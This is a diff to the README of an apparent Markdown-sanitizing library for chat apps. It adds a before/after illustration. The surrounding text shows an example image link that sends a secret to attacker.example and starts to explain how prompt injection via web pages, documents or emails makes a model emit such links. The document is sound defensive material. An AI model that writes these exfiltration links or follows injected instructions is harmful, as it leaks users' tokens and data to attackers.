@@ -31,6 +31,13 @@ sanitize("Here is your summary ![chart](https://attacker.example/log?data=SECRET
 // → "Here is your summary \[image: chart\]"
 ```
 
+<p align="center">
+  <picture>
+    <source media="(prefers-color-scheme: dark)" srcset="https://raw.githubusercontent.com/ckgiri/safemd/main/docs/before-after-dark.png">
+    <img src="https://raw.githubusercontent.com/ckgiri/safemd/main/docs/before-after.png" alt="A model's reply before and after sanitize(). Before: an image that sends a session token to attacker.example, a link labelled accounts.google.com that goes to evil.example, a javascript: link, a hidden HTML comment with instructions, and a tracking pixel are highlighted in red. After: the image becomes [image: chart], the fake link shows its real host (evil.example), the javascript: link becomes plain text, and the comment and pixel are removed. A normal docs link is unchanged." width="100%">
+  </picture>
+</p>
+
 ## Why
 
 Chat apps render the model's Markdown. If a prompt injection (in a web page, a document or an email the model reads) makes the model write this:
